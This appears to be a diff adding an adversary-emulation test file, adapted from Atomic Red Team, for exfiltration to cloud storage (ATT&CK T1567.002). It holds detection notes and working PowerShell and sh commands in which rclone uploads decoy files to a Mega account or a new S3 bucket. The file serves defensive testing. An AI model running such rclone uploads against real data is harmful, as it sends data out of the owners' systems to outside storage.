@@ -1,0 +1,164 @@
+attack_technique: T1567.002
+display_name: 'Exfiltration Over Web Service: Exfiltration to Cloud Storage'
+tactics:
+  - exfiltration
+description: Adversaries upload stolen data to cloud storage services (Mega, S3, Dropbox, Google Drive), often with
+  rclone, so the traffic blends with normal HTTPS to well-known providers.
+defenses:
+  - Blocking or alerting on cloud storage services the organisation does not use.
+  - Application control for rclone and similar sync tools.
+  - DLP and upload-volume alerting at the proxy.
+tests:
+  - id: 7a26c2e0-8428-4b37-bb15-c1a6d45a4a08
+    name: Decoy files uploaded to Mega with rclone
+    description: Uploads ten decoy files to a folder in a Mega account with rclone, the way ransomware operators move
+      stolen data before encrypting.
+    source:
+      type: art
+      art_guid: 8529ee44-279a-4a19-80bf-b846a40dda58
+      art_name: Exfiltrate data with rclone to cloud Storage - Mega (Windows)
+      changes: Uses your own lab Mega account from SIMTEST_MEGA_USER and SIMTEST_MEGA_PASSWORD (ART ships a shared
+        third-party account's password in the test); the remote is defined in environment variables with the password
+        obscured by rclone, so no rclone.conf is written (ART overwrites %APPDATA%\rclone\rclone.conf and its cleanup
+        deletes the whole folder, destroying your own rclone remotes, and writes the password unobscured, which Mega's
+        backend rejects); only decoy files are sent, to a folder whose name is random; rclone comes from the hash-pinned
+        manifest; cleanup purges that remote folder and keeps the local folder if the purge fails, so the verify step
+        catches it.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    dependencies:
+      - tool: rclone
+      - check: if ($env:SIMTEST_MEGA_USER -and $env:SIMTEST_MEGA_PASSWORD) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: SIMTEST_MEGA_USER and SIMTEST_MEGA_PASSWORD hold a lab Mega account's credentials
+    execute:
+      shell: powershell
+      command: |
+        $d = "$env:TEMP\simtest-T1567.002-mega"
+        Remove-Item $d -Recurse -Force -ErrorAction SilentlyContinue
+        New-Item -ItemType Directory "$d\data" -Force | Out-Null
+        Expand-Archive -Path "#{tool:rclone}" -DestinationPath "$d\bin" -Force
+        $rclone_bin = (Get-ChildItem $d -Recurse -Filter rclone.exe | Select-Object -First 1).FullName
+        if (-not $rclone_bin) { Write-Error "rclone.exe not found"; exit 1 }
+        1..10 | ForEach-Object { Set-Content "$d\data\simtest-decoy-$_.txt" "SimTest decoy file $_ - no real data" }
+        $folder = "simtest-T1567002-" + [guid]::NewGuid().ToString("N").Substring(0, 8)
+        Set-Content "$d\folder.txt" $folder
+        $env:RCLONE_CONFIG = "$d\rclone.conf"
+        $env:RCLONE_CONFIG_SIMTESTMEGA_TYPE = "mega"
+        $env:RCLONE_CONFIG_SIMTESTMEGA_USER = $env:SIMTEST_MEGA_USER
+        $env:RCLONE_CONFIG_SIMTESTMEGA_PASS = ($env:SIMTEST_MEGA_PASSWORD | & $rclone_bin obscure -)
+        & $rclone_bin copy --max-size 1700k "$d\data" "simtestmega:$folder" -v
+        if ($LASTEXITCODE -ne 0) { exit 1 }
+        $n = @(& $rclone_bin lsf "simtestmega:$folder").Count
+        Write-Output "$n file(s) now in Mega folder $folder"
+        if ($n -lt 10) { exit 1 }
+        exit 0
+      timeout_seconds: 900
+    success_criteria: rclone uploads all ten decoy files to the Mega folder.
+    cleanup:
+      shell: powershell
+      command: |
+        $d = "$env:TEMP\simtest-T1567.002-mega"
+        if (-not (Test-Path "$d\folder.txt")) { Remove-Item $d -Recurse -Force -ErrorAction SilentlyContinue; exit 0 }
+        $rclone_bin = (Get-ChildItem $d -Recurse -Filter rclone.exe | Select-Object -First 1).FullName
+        if (-not $rclone_bin) { Write-Error "rclone.exe not found"; exit 1 }
+        $folder = (Get-Content "$d\folder.txt").Trim()
+        $env:RCLONE_CONFIG = "$d\rclone.conf"
+        $env:RCLONE_CONFIG_SIMTESTMEGA_TYPE = "mega"
+        $env:RCLONE_CONFIG_SIMTESTMEGA_USER = $env:SIMTEST_MEGA_USER
+        $env:RCLONE_CONFIG_SIMTESTMEGA_PASS = ($env:SIMTEST_MEGA_PASSWORD | & $rclone_bin obscure -)
+        & $rclone_bin purge "simtestmega:$folder"
+        if ($LASTEXITCODE -ne 0) { Write-Error "could not purge $folder from Mega"; exit 1 }
+        Remove-Item Env:RCLONE_CONFIG*
+        Set-Location $env:TEMP
+        Remove-Item $d -Recurse -Force
+      verify: if (Test-Path "$env:TEMP\simtest-T1567.002-mega") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: rclone (or a renamed copy) started on endpoints, connections to cloud storage APIs (g.api.mega.co.nz,
+        s3.amazonaws.com) from hosts that do not normally use them, and large uploads right after file staging.
+      false_positives: Backup and sync jobs use rclone and cloud storage; new destinations, unusual hosts and off-hours
+        bulk uploads are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1567/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1567.002/T1567.002.yaml
+
+  - id: aabb12d7-987c-4f99-a3f9-9e41014444bd
+    name: Decoy files uploaded with rclone to a new S3 bucket
+    description: Creates an S3 bucket with a random name, then uploads ten decoy files to it with rclone.
+    source:
+      type: art
+      art_guid: a4b74723-5cee-4300-91c3-5e34166909b4
+      art_name: Exfiltrate data with rclone to cloud Storage - AWS S3
+      changes: Rewritten in sh with the AWS CLI creating the bucket (ART needs PowerShell on Linux and downloads whichever
+        Terraform and rclone release is current); rclone and the AWS CLI must already be installed; the rclone remote
+        is defined in environment variables, so no rclone.conf is written; the bucket name is kept in a private folder
+        and cleanup deletes only that bucket, keeping the folder if the deletion fails so the verify step catches
+        it.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      aws_region:
+        description: Region for the bucket.
+        type: string
+        default: us-east-1
+      aws_profile:
+        description: AWS CLI profile to use.
+        type: string
+        default: default
+    dependencies:
+      - check: command -v rclone >/dev/null 2>&1 && command -v aws >/dev/null 2>&1 && AWS_PROFILE="#{aws_profile}"
+          aws sts get-caller-identity >/dev/null 2>&1
+        shell: sh
+        description: rclone and the AWS CLI are installed and the AWS profile has working credentials
+    execute:
+      shell: sh
+      command: |
+        d="${TMPDIR:-/tmp}/simtest-T1567.002-s3"
+        rm -rf "$d"; mkdir -p "$d/data" && chmod 700 "$d" || exit 1
+        export AWS_PROFILE="#{aws_profile}"
+        i=1; while [ $i -le 10 ]; do echo "SimTest decoy file $i - no real data" > "$d/data/simtest-decoy-$i.txt"; i=$((i+1)); done
+        b="simtest-exfil-$(LC_ALL=C tr -dc a-z0-9 </dev/urandom | head -c 16)"
+        aws s3 mb "s3://$b" --region "#{aws_region}" || exit 1
+        echo "$b" > "$d/bucket"
+        export RCLONE_CONFIG="$d/rclone.conf" RCLONE_CONFIG_SIMTESTS3_TYPE=s3 RCLONE_CONFIG_SIMTESTS3_PROVIDER=AWS RCLONE_CONFIG_SIMTESTS3_ENV_AUTH=true RCLONE_CONFIG_SIMTESTS3_REGION="#{aws_region}"
+        rclone copy --max-size 1700k "$d/data/" "simtests3:$b" || exit 1
+        n=$(aws s3 ls "s3://$b/" --region "#{aws_region}" | wc -l)
+        echo "$n object(s) in s3://$b"
+        [ "$n" -ge 10 ] || exit 1
+      timeout_seconds: 900
+    success_criteria: rclone uploads all ten decoy files to the new bucket.
+    cleanup:
+      shell: sh
+      command: |-
+        d="${TMPDIR:-/tmp}/simtest-T1567.002-s3"
+        if [ -f "$d/bucket" ]; then
+          export AWS_PROFILE="#{aws_profile}"
+          aws s3 rb "s3://$(cat "$d/bucket")" --force --region "#{aws_region}" || exit 1
+        fi
+        rm -rf "$d"
+      verify: '[ ! -e "${TMPDIR:-/tmp}/simtest-T1567.002-s3" ]'
+    analyst_notes:
+      triage: rclone (or a renamed copy) started on endpoints, connections to cloud storage APIs (g.api.mega.co.nz,
+        s3.amazonaws.com) from hosts that do not normally use them, and large uploads right after file staging.
+      false_positives: Backup and sync jobs use rclone and cloud storage; new destinations, unusual hosts and off-hours
+        bulk uploads are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1567/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1567.002/T1567.002.yaml
